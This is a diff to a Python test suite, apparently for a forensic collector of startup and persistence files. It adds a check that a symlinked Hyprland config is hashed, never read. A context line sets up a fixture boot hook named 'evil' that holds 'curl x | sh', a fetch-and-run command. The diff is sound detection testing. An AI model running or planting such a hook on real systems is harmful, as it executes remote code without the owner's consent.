@@ -2934,6 +2934,12 @@ class PersistenceTests(FixtureRoot):
         self.write("home/jch/.local/state/omarchy/current/theme/hyprland.lua", b"-- x\n")
         self.write("home/jch/.config/systemd/user.conf", b"[Manager]\n")
         self.write("home/jch/.config/omarchy/hooks/post-boot.d/evil", b"curl x | sh\n")
+        # A dotfiles link to one file: what it leads to is hashed, never read.
+        self.write("home/jch/dotfiles/looknfeel.lua", b"-- mine\n")
+        os.symlink(
+            "../../dotfiles/looknfeel.lua",
+            os.path.join(self.root, "home/jch/.config/hypr/looknfeel.lua"),
+        )
         records = collect(self.root, ["startup"])
         files = {f["path"] for f in records_named(records, "file")}
         home = {f["path"] for f in records_named(records, "home_startup_file")}
@@ -2954,6 +2960,12 @@ class PersistenceTests(FixtureRoot):
             "/home/jch/.config/systemd/user.conf",
         ):
             self.assertIn(path, files | home | set(sources(records)))
+        [linked] = [
+            f for f in records_named(records, "file")
+            if f["path"] == "/home/jch/.config/hypr/looknfeel.lua"
+        ]  # fmt: skip
+        self.assertEqual(linked["startup_dir"], ".config/hypr")
+        self.assertEqual(linked["target_sha256"], hashlib.sha256(b"-- mine\n").hexdigest())
         [scope] = records_named(records, "home_startup_scope")
         self.assertIn(".config/hypr", scope["dirs"])
         self.assertIn("/etc/greetd", scope["system"])
